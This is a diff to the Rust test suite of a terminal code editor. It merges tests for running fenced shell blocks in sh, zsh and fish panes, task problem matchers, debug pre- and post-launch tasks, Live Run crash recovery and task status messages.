-    // `sh` blocks run in the pane's own shell through eval: a `cd` in the
-    // block persists after it.
-    let sh = super::fence_command(
-        "sh",
-        "cd /\necho 'hi!'\n",
-        &tmp.path().join("blocks"),
-        "/bin/sh",
-    );
+
+    // `sh` blocks run in the pane's own shell through eval: `cd` persists.
+    let sh = super::fence_command("sh", "cd /\necho 'hi!'\n", &scripts, "/bin/sh");
     assert!(sh.starts_with("eval \"$(printf '%b' "), "{sh}");
     let probe = format!("{}; pwd", sh.trim_end_matches('\r'));
     assert_eq!(run_typed_line(&probe, tmp.path()), "hi!\n/\n");
+
+    // Multi-line `sh` block is one typed line and reports every line + final exit.
+    let code = "echo step-1\nls does-not-exist-920\necho step-3\n(exit 3)\n";
+    let cmd = super::fence_command("sh", code, &scripts, "/bin/sh");
+    assert_eq!(cmd.matches(['\r', '\n']).count(), 1, "{cmd:?}");
+    assert!(cmd.ends_with('\r'), "{cmd:?}");
+    let probe = format!("{}; echo exit=$?", cmd.trim_end_matches('\r'));
+    let out = run_typed_line(&probe, tmp.path());
+    assert!(out.starts_with("step-1\nstep-3\nexit=3\n"), "{out:?}");
+    assert!(out.contains("does-not-exist-920"), "{out:?}");
+
+    // `\` continuations travel as octal escapes, never `\\`.
+    let cont = super::fence_command("sh", "echo one \\\n  two\n", &scripts, "/bin/sh");
+    assert!(!cont.contains("\\\\"), "{cont:?}");
+    assert_eq!(run_typed_line(&cont, tmp.path()), "one two\n");
 }
 
-/// #1367: zsh at its prompt reads `#` as a word unless `interactive_comments`
-/// is set, and it is off by default, so a one-line block's comment printed
-/// or failed with exit 127. Typed into an interactive zsh with no startup
-/// files, as a pane's prompt reads it, the block's comment is a comment, and
-/// a `#` inside a word or quotes is kept.
+/// #920, #1367: interactive zsh handles `#` comments without
+/// `interactive_comments`, and fish panes `source` multi-line blocks via `psub`
+/// (without `$(...)`), preserving `cd` and stdin.
 #[test]
-fn a_shell_block_with_a_comment_runs_in_an_interactive_zsh() {
+fn fence_command_handles_interactive_zsh_comments_and_fish_psub() {
+    use std::io::Write;
     let tmp = tempfile::tempdir().unwrap();
     let scripts = tmp.path().join("blocks");
+
+    // Interactive zsh comments (#1367).
     let mut typed = String::new();
     for code in [
         "echo done  # trailing note\n",
@@ -914,9 +793,7 @@ fn a_shell_block_with_a_comment_runs_in_an_interactive_zsh() {
         typed += super::fence_command("sh", code, &scripts, "/bin/zsh").trim_end_matches('\r');
         typed += "\necho exit=$?\n";
     }
-    // Prompts and the partial-line mark blanked, so the output compared is
-    // only what the blocks print, whatever this zsh's defaults are.
-    let Ok(mut zsh) = std::process::Command::new("zsh")
+    if let Ok(mut zsh) = std::process::Command::new("zsh")
         .args(["-f", "-i"])
         .env("HOME", tmp.path())
         .env("PS1", "")
@@ -928,60 +805,28 @@ fn a_shell_block_with_a_comment_runs_in_an_interactive_zsh() {
         .stdout(std::process::Stdio::piped())
         .stderr(std::process::Stdio::piped())
         .spawn()
-    else {
-        return;
-    };
-    use std::io::Write;
-    zsh.stdin
-        .take()
-        .unwrap()
-        .write_all(typed.as_bytes())
-        .unwrap();
-    let out = zsh.wait_with_output().unwrap();
-    assert_eq!(
-        String::from_utf8_lossy(&out.stdout),
-        "done\nexit=0\nexit=0\n#a b#c\nexit=0\n",
-        "{}",
-        String::from_utf8_lossy(&out.stderr)
-    );
-}
+    {
+        zsh.stdin
+            .take()
+            .unwrap()
+            .write_all(typed.as_bytes())
+            .unwrap();
+        let out = zsh.wait_with_output().unwrap();
+        assert_eq!(
+            String::from_utf8_lossy(&out.stdout),
+            "done\nexit=0\nexit=0\n#a b#c\nexit=0\n",
+            "{}",
+            String::from_utf8_lossy(&out.stderr)
+        );
+    }
 
-/// #920: a shell block of several lines reaches the shell as ONE command
-/// line, so the shell reports one outcome for it: every line's output and
-/// the status the block ends with, as `sh` running it as a script would.
-#[test]
-fn a_multi_line_shell_block_is_typed_as_one_command() {
-    let tmp = tempfile::tempdir().unwrap();
-    let scripts = tmp.path().join("blocks");
-    let code = "echo step-1\nls does-not-exist-920\necho step-3\n(exit 3)\n";
-    let cmd = super::fence_command("sh", code, &scripts, "/bin/sh");
-    assert_eq!(cmd.matches(['\r', '\n']).count(), 1, "{cmd:?}");
-    assert!(cmd.ends_with('\r'), "{cmd:?}");
-    let probe = format!("{}; echo exit=$?", cmd.trim_end_matches('\r'));
-    let out = run_typed_line(&probe, tmp.path());
-    assert!(out.starts_with("step-1\nstep-3\nexit=3\n"), "{out:?}");
-    assert!(out.contains("does-not-exist-920"), "{out:?}");
-    // A `\` continuation survives. The backslash travels as an octal
-    // escape, never as `\\`, which fish's single quotes would fold to one.
-    let cont = super::fence_command("sh", "echo one \\\n  two\n", &scripts, "/bin/sh");
-    assert!(!cont.contains("\\\\"), "{cont:?}");
-    assert_eq!(run_typed_line(&cont, tmp.path()), "one two\n");
-}
-
-/// #920: fish before 3.4 rejects `$(...)` as syntax, so a fish pane
-/// `source`s the block from a `psub` file, which runs it in the pane's own
-/// shell (a `cd` persists) on every fish, and leaves the block's stdin the
-/// pane's: a `read` in it still gets what the user types.
-#[test]
-fn a_multi_line_shell_block_in_a_fish_pane_is_sourced() {
-    let tmp = tempfile::tempdir().unwrap();
+    // Fish `source (... | psub)` shape and execution (#920).
     let code = "cd /\nread x; echo got $x\necho 'hi!'\t'back\\slash'\n";
-    let cmd = super::fence_command("sh", code, &tmp.path().join("blocks"), "/usr/bin/fish");
+    let cmd = super::fence_command("sh", code, &scripts, "/usr/bin/fish");
     assert!(cmd.starts_with("source (printf '%b' '"), "{cmd:?}");
     assert!(cmd.ends_with("' | psub)\r"), "{cmd:?}");
     assert!(!cmd.contains("$("), "{cmd:?}");
-    // Not `--no-config`, which fish before 3.3 lacks: an empty config home.
-    let Ok(mut fish) = std::process::Command::new("fish")
+    if let Ok(mut fish) = std::process::Command::new("fish")
         .arg("-c")
         .arg(format!("{}; pwd", cmd.trim_end_matches('\r')))
         .env("XDG_CONFIG_HOME", tmp.path())
@@ -989,16 +834,14 @@ fn a_multi_line_shell_block_in_a_fish_pane_is_sourced() {
         .stdin(std::process::Stdio::piped())
         .stdout(std::process::Stdio::piped())
         .spawn()
-    else {
-        return;
-    };
-    use std::io::Write;
-    fish.stdin.take().unwrap().write_all(b"typed\n").unwrap();
-    let out = fish.wait_with_output().unwrap();
-    assert_eq!(
-        String::from_utf8_lossy(&out.stdout),
-        "got typed\nhi! back\\slash\n/\n"
-    );
+    {
+        fish.stdin.take().unwrap().write_all(b"typed\n").unwrap();
+        let out = fish.wait_with_output().unwrap();
+        assert_eq!(
+            String::from_utf8_lossy(&out.stdout),
+            "got typed\nhi! back\\slash\n/\n"
+        );
+    }
 }
 
 /// #920: a block of several lines settles its capture on the WHOLE block.
@@ -1059,57 +902,18 @@ fn a_multi_line_blocks_capture_holds_every_line_and_the_blocks_exit() {
     assert!(written.contains("step-1\nc\nb\na\n"), "{written}");
 }
 
-/// Negative (#1630): when the file cannot be written the block is still
-/// typed whole, as the heredoc it was, rather than not run at all.
+/// #1240, #1522: task problem matchers exclude hints from PROBLEMS, combine
+/// matcher lists (`["$gcc", "$eslint-stylish"]`), exclusively own their pane
+/// when assigned, skip one post-watch rescan, and fall back to built-in scans
+/// when cleared.
 #[test]
-fn a_block_that_cannot_be_written_falls_back_to_the_heredoc() {
-    let tmp = tempfile::tempdir().unwrap();
-    let not_a_dir = tmp.path().join("blocks");
-    std::fs::write(&not_a_dir, "").unwrap();
-    let cmd = super::fence_command("python3", "print(1)\n", &not_a_dir, "/bin/sh");
-    assert_eq!(cmd, "python3 - <<'CROFT_BLOCK'\nprint(1)\nCROFT_BLOCK\r");
-    // A block holding the terminator gets a different one.
-    let tricky = "print(1)\nCROFT_BLOCK\n";
-    let cmd = super::fence_command("python3", tricky, &not_a_dir, "/bin/sh");
-    assert!(cmd.starts_with("python3 - <<'CROFT_BLOCK_1'\n"), "{cmd}");
-}
-
-/// Negative (#1630): writing a block clears day-old blocks and nothing else.
-#[test]
-fn writing_a_block_clears_only_old_blocks() {
-    let tmp = tempfile::tempdir().unwrap();
-    let scripts = tmp.path().join("blocks");
-    let first = super::stage_block(&scripts, "python3", "print(1)").unwrap();
-    let stale = scripts.join("block-1-0-0.py");
-    std::fs::write(&stale, "print(0)\n").unwrap();
-    let two_days = std::time::SystemTime::now() - std::time::Duration::from_secs(2 * 24 * 60 * 60);
-    std::fs::File::options()
-        .write(true)
-        .open(&stale)
-        .unwrap()
-        .set_modified(two_days)
-        .unwrap();
-    let other = scripts.join("notes.txt");
-    std::fs::write(&other, "keep").unwrap();
-    std::fs::File::options()
-        .write(true)
-        .open(&other)
-        .unwrap()
-        .set_modified(two_days)
-        .unwrap();
-    let second = super::stage_block(&scripts, "python3", "print(2)").unwrap();
-    assert!(!stale.exists(), "a day-old block is cleared");
-    assert!(first.exists() && second.exists() && other.exists());
-}
-
-/// #1522: a task or terminal problem matcher can emit `hint` severity too;
-/// those build rows stay out of the PROBLEMS list and its count as well.
-#[test]
-fn task_matcher_hints_stay_out_of_the_problems_list_and_its_count() {
+fn task_problem_matchers_filter_hints_combine_lists_and_yield_to_watch() {
     use crate::lsp::manager::DiagnosticSeverity;
     use crate::widgets::problems::ProblemItem;
     let tmp = tempfile::tempdir().unwrap();
     let mut app = App::new(tmp.path().to_path_buf()).unwrap();
+
+    // Hints stay out of the PROBLEMS list and count (#1522).
     let a = tmp.path().join("a.rs");
     let row = |line: u32, severity: DiagnosticSeverity| ProblemItem {
         line,
@@ -1141,6 +945,61 @@ fn task_matcher_hints_stay_out_of_the_problems_list_and_its_count() {
         .flat_map(|g| g.items.iter().map(move |i| (&g.path, i.severity)))
         .collect();
     assert_eq!(listed, vec![(&a, DiagnosticSeverity::Warning)]);
+    app.build_diagnostics.clear();
+    app.rebuild_problems();
+
+    // Matcher lists report every listed matcher's problems (#1240).
+    let matcher =
+        crate::problem_matchers::from_tasks_json(&serde_json::json!(["$gcc", "$eslint-stylish"]))
+            .map(std::sync::Arc::new);
+    app.assign_task_matcher(9, matcher);
+    let list_out = "bad.c:3:10: error: 'y' undeclared\n\nweb/app.js\n  1:5  error  a is unused  no-unused-vars\n";
+    assert!(app.apply_build_scan(9, Some(tmp.path()), "gcc -c bad.c; ./lint.sh", list_out));
+    let mut files: Vec<String> = app
+        .problems
+        .groups()
+        .iter()
+        .map(|g| g.path.file_name().unwrap().to_string_lossy().into_owned())
+        .collect();
+    files.sort();
+    assert_eq!(files, ["app.js", "bad.c"]);
+    app.build_diagnostics.clear();
+    app.rebuild_problems();
+
+    // An assigned pane matcher is exclusive, yields to a watch publish for one
+    // rescan, and restores built-in scanning once cleared.
+    let cwd = tmp.path().join("proj");
+    std::fs::create_dir(&cwd).unwrap();
+    let gcc = std::sync::Arc::new(crate::problem_matchers::well_known("$gcc").unwrap());
+    app.assign_task_matcher(7, Some(gcc));
+    let out = "main.c:7:3: error: expected ';'\nsrc/app.ts(4,10): error TS2322: nope\n";
+    assert!(app.apply_build_scan(7, Some(&cwd), "make", out));
+    let groups = app.problems.groups().to_vec();
+    assert_eq!(groups.len(), 1, "{groups:?}");
+    assert!(groups[0].path.ends_with("main.c"));
+
+    assert!(app.install_build_diags(
+        7,
+        Some(&cwd),
+        Vec::new(),
+        crate::build_matchers::DEFAULT_TABSTOP
+    ));
+    assert!(app.problems.groups().is_empty(), "empty batch clears");
+    app.watch_published_panes.insert(7);
+    assert!(
+        !app.apply_build_scan(7, Some(&cwd), "tsc --watch", out),
+        "the post-watch rescan is skipped"
+    );
+    assert!(app.apply_build_scan(7, Some(&cwd), "make", "main.c:1:1: error: x\n"));
+    assert_eq!(app.problems.groups().len(), 1);
+
+    app.assign_task_matcher(7, None);
+    assert!(app.apply_build_scan(7, Some(&cwd), "make", out));
+    assert_eq!(
+        app.problems.groups().len(),
+        2,
+        "without the task matcher both formats report"
+    );
 }
 
 /// Resident seating never replays a persisted task: a stale record carrying
@@ -1181,105 +1040,6 @@ fn resident_seating_never_replays_a_persisted_task() {
         *seen_task.borrow(),
         None,
         "the seat must never carry a persisted task"
-    );
-}
-
-/// A task declaring `["$gcc", "$eslint-stylish"]` puts both tools' errors
-/// in PROBLEMS, not just the first matcher's (#1240).
-#[test]
-fn a_task_with_a_matcher_list_reports_every_matchers_problems() {
-    let tmp = tempfile::tempdir().unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    let matcher =
-        crate::problem_matchers::from_tasks_json(&serde_json::json!(["$gcc", "$eslint-stylish"]))
-            .map(std::sync::Arc::new);
-    app.assign_task_matcher(9, matcher);
-    let out = "bad.c:3:10: error: 'y' undeclared\n\nweb/app.js\n  1:5  error  a is unused  no-unused-vars\n";
-    assert!(app.apply_build_scan(9, Some(tmp.path()), "gcc -c bad.c; ./lint.sh", out));
-    let mut files: Vec<String> = app
-        .problems
-        .groups()
-        .iter()
-        .map(|g| g.path.file_name().unwrap().to_string_lossy().into_owned())
-        .collect();
-    files.sort();
-    assert_eq!(files, ["app.js", "bad.c"]);
-}
-
-#[test]
-fn missing_pre_launch_task_and_stale_selection_error_loudly() {
-    let tmp = tempfile::tempdir().unwrap();
-    std::fs::create_dir_all(tmp.path().join(".croft")).unwrap();
-    std::fs::write(
-        tmp.path().join(".croft/launch.json"),
-        r#"[ { "name": "Built", "type": "lldb", "program": "/nope/bin", "preLaunchTask": "make everything" } ]"#,
-    )
-    .unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    app.open_debug_config_picker();
-    app.list_picker.as_mut().unwrap().selected = 1;
-    app.confirm_list_picker();
-    assert!(
-        app.status
-            .contains("preLaunchTask \"make everything\" not found"),
-        "{}",
-        app.status
-    );
-    assert!(
-        app.pending_debug_launch.is_none(),
-        "nothing parked on error"
-    );
-
-    // A selection whose config was deleted falls back to zero-config.
-    app.selected_debug_config = Some(String::from("Deleted"));
-    app.start_selected_debug();
-    assert_eq!(app.selected_debug_config, None, "stale selection cleared");
-}
-
-#[test]
-fn a_task_problem_matcher_owns_its_pane_and_watch_publishes_win() {
-    let tmp = tempfile::tempdir().unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    let cwd = tmp.path().join("proj");
-    std::fs::create_dir(&cwd).unwrap();
-
-    // A tasks.json "$gcc" matcher is exclusive for its pane: gcc-shaped
-    // rows report, the tsc-shaped line in the same output does not
-    // (VS Code's model — an explicit matcher replaces the defaults).
-    let gcc = std::sync::Arc::new(crate::problem_matchers::well_known("$gcc").unwrap());
-    app.assign_task_matcher(7, Some(gcc));
-    let out = "main.c:7:3: error: expected ';'\nsrc/app.ts(4,10): error TS2322: nope\n";
-    assert!(app.apply_build_scan(7, Some(&cwd), "make", out));
-    let groups = app.problems.groups().to_vec();
-    assert_eq!(groups.len(), 1, "{groups:?}");
-    assert!(groups[0].path.ends_with("main.c"));
-
-    // A watch publish replaces the pane's batch wholesale — and the
-    // watcher's own exit (a FinishedCommand rescan over its whole
-    // history) must not resurrect old cycles: that one scan is skipped.
-    assert!(app.install_build_diags(
-        7,
-        Some(&cwd),
-        Vec::new(),
-        crate::build_matchers::DEFAULT_TABSTOP
-    ));
-    assert!(app.problems.groups().is_empty(), "empty batch clears");
-    app.watch_published_panes.insert(7);
-    assert!(
-        !app.apply_build_scan(7, Some(&cwd), "tsc --watch", out),
-        "the post-watch rescan is skipped"
-    );
-    // One skip only: the pane's next ordinary command scans normally.
-    assert!(app.apply_build_scan(7, Some(&cwd), "make", "main.c:1:1: error: x\n"));
-    assert_eq!(app.problems.groups().len(), 1);
-
-    // Clearing the assignment restores the built-in first-match scan.
-    app.assign_task_matcher(7, None);
-    assert!(app.apply_build_scan(7, Some(&cwd), "make", out));
-    assert_eq!(
-        app.problems.groups().len(),
-        2,
-        "without the task matcher both formats report"
     );
 }
 
@@ -1363,48 +1123,63 @@ fn a_task_pane_whose_shell_left_the_directory_is_not_reused() {
     );
 }
 
-/// #250: a config's `postDebugTask` runs when the user stops the session.
+/// #250, #867: missing `preLaunchTask` and stale debug config selections error
+/// cleanly; `postDebugTask` runs once on user stop or natural session exit,
+/// stays idle when no session ran, and preserves missing-task notices over the
+/// end message.
 #[test]
-fn stopping_a_session_runs_its_post_debug_task_once() {
+fn debug_pre_and_post_launch_tasks_and_stale_selection() {
+    // Missing preLaunchTask and stale debug config selection.
+    let tmp = tempfile::tempdir().unwrap();
+    std::fs::create_dir_all(tmp.path().join(".croft")).unwrap();
+    std::fs::write(
+        tmp.path().join(".croft/launch.json"),
+        r#"[ { "name": "Built", "type": "lldb", "program": "/nope/bin", "preLaunchTask": "make everything" } ]"#,
+    )
+    .unwrap();
+    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
+    app.open_debug_config_picker();
+    app.list_picker.as_mut().unwrap().selected = 1;
+    app.confirm_list_picker();
+    assert!(
+        app.status
+            .contains("preLaunchTask \"make everything\" not found"),
+        "{}",
+        app.status
+    );
+    assert!(app.pending_debug_launch.is_none());
+    app.selected_debug_config = Some(String::from("Deleted"));
+    app.start_selected_debug();
+    assert_eq!(app.selected_debug_config, None, "stale selection cleared");
+
+    // Stopping with no running session does not trigger postDebugTask.
     let (_tmp, mut app) = app_with_cleanup_task();
+    app.debug.post_tasks = vec![String::from("cleanup")];
+    app.debug_stop_by_user();
+    assert_eq!(last_task_label(&app), None);
+
+    // User stop runs postDebugTask once and drains the list.
     app.debug.sessions.push("A", stub_member(false));
     app.debug.post_tasks = vec![String::from("cleanup")];
     app.debug_stop_by_user();
     assert_eq!(last_task_label(&app).as_deref(), Some("cleanup"));
     assert!(app.debug.post_tasks.is_empty(), "it runs once, not again");
-}
 
-/// With nothing running there is no session to clean up after: a launch
-/// that failed before a session started must not trigger the task.
-#[test]
-fn stopping_with_no_session_runs_no_post_debug_task() {
-    let (_tmp, mut app) = app_with_cleanup_task();
-    app.debug.post_tasks = vec![String::from("cleanup")];
-    app.debug_stop_by_user();
-    assert_eq!(last_task_label(&app), None);
-}
-
-/// #250: a session that ends by itself runs the task too.
-#[test]
-fn a_session_ending_on_its_own_runs_its_post_debug_task() {
+    // Natural session termination runs postDebugTask too.
     let (_tmp, mut app) = app_with_cleanup_task();
     app.debug.sessions.push("A", stub_member(true));
     app.debug.post_tasks = vec![String::from("cleanup")];
     poll_until_shrinks(&mut app, 1);
-    assert!(app.debug.sessions.is_empty(), "the stub terminated");
+    assert!(app.debug.sessions.is_empty());
     assert_eq!(last_task_label(&app).as_deref(), Some("cleanup"));
-}
 
-/// #867 guard: a postDebugTask reports after the end, so its message is
-/// the one left on the status line, not the end message.
-#[test]
-fn a_post_debug_task_message_outlives_the_end_message() {
+    // Missing postDebugTask message outlives the session-ended status (#867).
     let tmp = tempfile::tempdir().unwrap();
     let mut app = App::new(tmp.path().to_path_buf()).unwrap();
     app.debug.sessions.push("out.py", stub_member(true));
     app.debug.post_tasks = vec![String::from("missing")];
     poll_until_shrinks(&mut app, 1);
-    assert!(app.debug.sessions.is_empty(), "the stub terminated");
+    assert!(app.debug.sessions.is_empty());
     assert!(
         app.status
             .starts_with("postDebugTask \"missing\" not found"),
@@ -1414,35 +1189,6 @@ fn a_post_debug_task_message_outlives_the_end_message() {
 }
 
 // ---- Live Run (Cmd+K V) ----
-
-#[test]
-fn live_run_refuses_a_file_that_is_not_python() {
-    let tmp = tempfile::tempdir().unwrap();
-    let mut app = app_with_open_file(tmp.path(), "notes.txt", "hello\n");
-    app.run_command(crate::widgets::command_palette::Command::ToggleLiveRun);
-    assert!(app.live_run_files.is_empty(), "nothing is armed");
-    assert!(app.status.contains("Python"), "{}", app.status);
-}
-
-#[test]
-fn live_run_arms_only_the_active_file_and_disarming_clears_its_trailers() {
-    let tmp = tempfile::tempdir().unwrap();
-    let mut app = app_with_open_file(tmp.path(), "a.py", "x = 1\n");
-    let path = app.editor.path.clone().unwrap();
-    app.run_command(crate::widgets::command_palette::Command::ToggleLiveRun);
-    assert_eq!(
-        app.live_run_files.iter().collect::<Vec<_>>(),
-        vec![&path],
-        "exactly the active file is armed"
-    );
-    app.editor.live_run = Some(crate::live_run::View::default());
-    app.run_command(crate::widgets::command_palette::Command::ToggleLiveRun);
-    assert!(app.live_run_files.is_empty());
-    assert!(
-        app.editor.live_run.is_none(),
-        "a disarmed file keeps no trailers"
-    );
-}
 
 /// The whole loop against a real interpreter, when the machine has one:
 /// arm, tick until the run lands, and find its values on the tab.
@@ -1483,50 +1229,57 @@ fn tick_live_run_until(app: &mut App, what: &str, mut done: impl FnMut(&App) -> 
     });
 }
 
-/// #2597: Live Run's runner crashing on the armed file's run is started
-/// again, and the file is sent to the fresh one, so its values land
-/// instead of staying frozen for good.
+/// #2597, #2600: Live Run refuses non-Python files, arms/disarms only the
+/// active Python file (clearing trailers), automatically restarts after one
+/// runner crash, stops once after two rapid crashes until re-armed, and
+/// recovers when re-armed after an unseen second crash.
 #[test]
-fn live_run_whose_runner_crashed_runs_the_file_again() {
+fn live_run_toggling_and_runner_crash_recovery() {
+    use crate::widgets::command_palette::Command;
     let tmp = tempfile::tempdir().unwrap();
+
+    // Non-Python files are refused.
+    let mut app = app_with_open_file(tmp.path(), "notes.txt", "hello\n");
+    app.run_command(Command::ToggleLiveRun);
+    assert!(app.live_run_files.is_empty());
+    assert!(app.status.contains("Python"), "{}", app.status);
+
+    // Arming and disarming a Python file clears its trailers.
+    let mut app = app_with_open_file(tmp.path(), "a.py", "x = 1\n");
+    let path = app.editor.path.clone().unwrap();
+    app.run_command(Command::ToggleLiveRun);
+    assert_eq!(app.live_run_files.iter().collect::<Vec<_>>(), vec![&path]);
+    app.editor.live_run = Some(crate::live_run::View::default());
+    app.run_command(Command::ToggleLiveRun);
+    assert!(app.live_run_files.is_empty() && app.editor.live_run.is_none());
+
+    // Single crash restarts and lands the run.
     let mut app = app_with_open_file(tmp.path(), "a.py", "x = 1\n");
     app.live_run_runner = Some(crate::live_run::Runner::crashing(1));
-    app.run_command(crate::widgets::command_palette::Command::ToggleLiveRun);
+    app.run_command(Command::ToggleLiveRun);
     tick_live_run_until(&mut app, "the run after the crash", |app| {
         app.editor.live_run.is_some()
     });
     assert_eq!(app.status, "Live Run: ok (stand-in)");
-}
 
-/// #2597: a runner that crashes again soon after its restart stops and
-/// says so, and turning Live Run on for a file starts it again.
-#[test]
-fn live_run_whose_runner_crashed_twice_stops_until_turned_on() {
-    let tmp = tempfile::tempdir().unwrap();
+    // Two rapid crashes stop the runner once until re-armed.
     let mut app = app_with_open_file(tmp.path(), "a.py", "x = 1\n");
     app.live_run_runner = Some(crate::live_run::Runner::crashing(2));
-    app.run_command(crate::widgets::command_palette::Command::ToggleLiveRun);
+    app.run_command(Command::ToggleLiveRun);
     tick_live_run_until(&mut app, "the runner to stop", |app| {
         app.status == LIVE_RUN_STOPPED
     });
-    assert!(app.editor.live_run.is_none(), "no run landed");
+    assert!(app.editor.live_run.is_none());
     app.status.clear();
     app.tick_live_run();
     assert_eq!(app.status, "", "it says so once");
-    app.run_command(crate::widgets::command_palette::Command::ToggleLiveRun);
-    app.run_command(crate::widgets::command_palette::Command::ToggleLiveRun);
+    app.run_command(Command::ToggleLiveRun);
+    app.run_command(Command::ToggleLiveRun);
     tick_live_run_until(&mut app, "the run after turning it on", |app| {
         app.editor.live_run.is_some()
     });
-}
 
-/// Codex's finding on #2600: a runner whose second crash no tick has seen
-/// yet is started again when Live Run is turned on for a file, and the
-/// file runs, instead of the next tick finding it stopped with the file
-/// marked as sent.
-#[test]
-fn live_run_turned_on_after_a_crash_no_tick_saw_runs_the_file() {
-    let tmp = tempfile::tempdir().unwrap();
+    // Unseen second crash recovers when Live Run is turned back on (#2600).
     let mut app = app_with_open_file(tmp.path(), "a.py", "x = 1\n");
     app.live_run_runner = Some(crate::live_run::Runner::crashing(2));
     let thread_ends = |app: &mut App| {
@@ -1536,28 +1289,28 @@ fn live_run_turned_on_after_a_crash_no_tick_saw_runs_the_file() {
             || app.live_run_runner.as_mut().unwrap().has_ended(),
         );
     };
-    app.run_command(crate::widgets::command_palette::Command::ToggleLiveRun);
+    app.run_command(Command::ToggleLiveRun);
     app.tick_live_run();
     thread_ends(&mut app);
-    // This tick sees the first crash, starts a fresh thread and sends the
-    // file again, which crashes it too, unseen.
     app.tick_live_run();
     thread_ends(&mut app);
-    app.run_command(crate::widgets::command_palette::Command::ToggleLiveRun);
-    app.run_command(crate::widgets::command_palette::Command::ToggleLiveRun);
+    app.run_command(Command::ToggleLiveRun);
+    app.run_command(Command::ToggleLiveRun);
     tick_live_run_until(&mut app, "the run after turning it on", |app| {
         app.editor.live_run.is_some()
     });
     assert_ne!(app.status, LIVE_RUN_STOPPED);
 }
 
-/// #856 (comment): a task set "Running <label>" and kept it after its pane
-/// was back at the prompt. The pane's command-finished report now replaces
-/// it with the exit code and how long the command took.
+/// #856: finished tasks and fenced blocks replace their own `"Running …"`
+/// status with exit code and elapsed time, leave newer or other tasks' statuses
+/// intact, and fall back to the long-command notice when a newer status won.
 #[test]
-fn a_finished_task_replaces_its_running_status_with_the_outcome() {
+fn finished_task_and_block_status_rules_and_guards() {
     let tmp = tempfile::tempdir().unwrap();
     let mut app = App::new(tmp.path().to_path_buf()).unwrap();
+
+    // Success and failure outcomes for tasks.
     let pane = app.run_project_task(long_task("make report")).unwrap();
     assert_eq!(app.status, "Running make report");
     finish_pane_command(&mut app, pane, Some(0), 300);
@@ -1567,14 +1320,8 @@ fn a_finished_task_replaces_its_running_status_with_the_outcome() {
     assert_eq!(app.status, "Running make check");
     finish_pane_command(&mut app, pane, Some(2), 1500);
     assert_eq!(app.status, "make check failed (exit 2, 1.5 s)");
-}
 
-/// #856 (comment): a runnable fenced block's "Running <pane>" is settled
-/// by its pane's command-finished report, as a task's is.
-#[test]
-fn a_finished_fenced_block_replaces_its_running_status_with_the_outcome() {
-    let tmp = tempfile::tempdir().unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
+    // Runnable fenced block outcome.
     app.run_block_in_pane(PendingRunBlock {
         pane_name: String::from("README.md:1"),
         cwd: tmp.path().to_path_buf(),
@@ -1587,14 +1334,45 @@ fn a_finished_fenced_block_replaces_its_running_status_with_the_outcome() {
         capture_timeout: None,
     });
     assert_eq!(app.status, "Running README.md:1");
-    let pane = app
+    let block_pane = app
         .terminals
         .iter()
         .find(|t| t.label() == "README.md:1")
         .expect("the block's pane")
         .uid();
-    finish_pane_command(&mut app, pane, Some(1), 300);
+    finish_pane_command(&mut app, block_pane, Some(1), 300);
     assert_eq!(app.status, "README.md:1 failed (exit 1, 0.3 s)");
+
+    // Newer status in the bar is not overwritten by a short task finishing.
+    let pane = app.run_project_task(long_task("make report")).unwrap();
+    app.status = String::from("Saved Makefile");
+    finish_pane_command(&mut app, pane, Some(0), 300);
+    assert_eq!(app.status, "Saved Makefile");
+
+    // Concurrent tasks settle only their own `"Running …"` status.
+    let b = app.run_project_task(long_task("b")).unwrap();
+    let a = app.run_project_task(long_task("a")).unwrap();
+    assert_ne!(a, b, "two tasks, two panes");
+    assert_eq!(app.status, "Running a");
+    finish_pane_command(&mut app, b, Some(0), 300);
+    assert_eq!(app.status, "Running a", "b's end is not a's");
+    finish_pane_command(&mut app, a, Some(0), 300);
+    assert_eq!(app.status, "a finished (exit 0, 0.3 s)");
+
+    // Unfocused long task reports its outcome, or falls back to long-command notice.
+    let pane = app.run_project_task(long_task("make report")).unwrap();
+    app.focus_pane(Pane::Editor);
+    finish_pane_command(&mut app, pane, Some(0), 12_000);
+    assert_eq!(app.status, "make report finished (exit 0, 12.0 s)");
+
+    let pane = app.run_project_task(long_task("make check")).unwrap();
+    app.focus_pane(Pane::Editor);
+    app.status = String::from("Saved Makefile");
+    finish_pane_command(&mut app, pane, Some(0), 12_000);
+    assert_eq!(
+        app.status,
+        "Command in Task: make check finished: exit 0 in 12.0s"
+    );
 }
 
 /// #912 (comment): a task typed into a shell that it then ends (`echo
@@ -1631,62 +1409,12 @@ fn a_task_that_exits_its_shell_reports_the_exit_code() {
     assert!(t.visible_text().contains("out_42"), "the output stays");
 }
 
-/// #856 guard: a task's finish settles only a status that still shows its
-/// run. Something newer in the bar (a save) stays.
-#[test]
-fn a_task_finishing_after_a_newer_status_leaves_that_status() {
-    let tmp = tempfile::tempdir().unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    let pane = app.run_project_task(long_task("make report")).unwrap();
-    app.status = String::from("Saved Makefile");
-    finish_pane_command(&mut app, pane, Some(0), 300);
-    assert_eq!(app.status, "Saved Makefile");
-}
-
-/// #856 guard: each task's finish settles its own status only. With task
-/// `a` started after `b`, the bar shows `a`'s run; `b` finishing first
-/// leaves it, and `a` finishing then reports `a`.
-#[test]
-fn a_second_task_finishing_leaves_the_first_tasks_running_status() {
-    let tmp = tempfile::tempdir().unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    let b = app.run_project_task(long_task("b")).unwrap();
-    let a = app.run_project_task(long_task("a")).unwrap();
-    assert_ne!(a, b, "two tasks, two panes");
-    assert_eq!(app.status, "Running a");
-    finish_pane_command(&mut app, b, Some(0), 300);
-    assert_eq!(app.status, "Running a", "b's end is not a's");
-    finish_pane_command(&mut app, a, Some(0), 300);
-    assert_eq!(app.status, "a finished (exit 0, 0.3 s)");
-}
-
-/// #856 guard: a task's outcome stands in for the long-command notice of a
-/// pane the user left only when the outcome is shown. With a newer status
-/// in the bar, the long task's end still gets the notice.
-#[test]
-fn a_long_task_reports_its_outcome_or_else_the_long_command_notice() {
-    let tmp = tempfile::tempdir().unwrap();
-    let mut app = App::new(tmp.path().to_path_buf()).unwrap();
-    let pane = app.run_project_task(long_task("make report")).unwrap();
-    app.focus_pane(Pane::Editor);
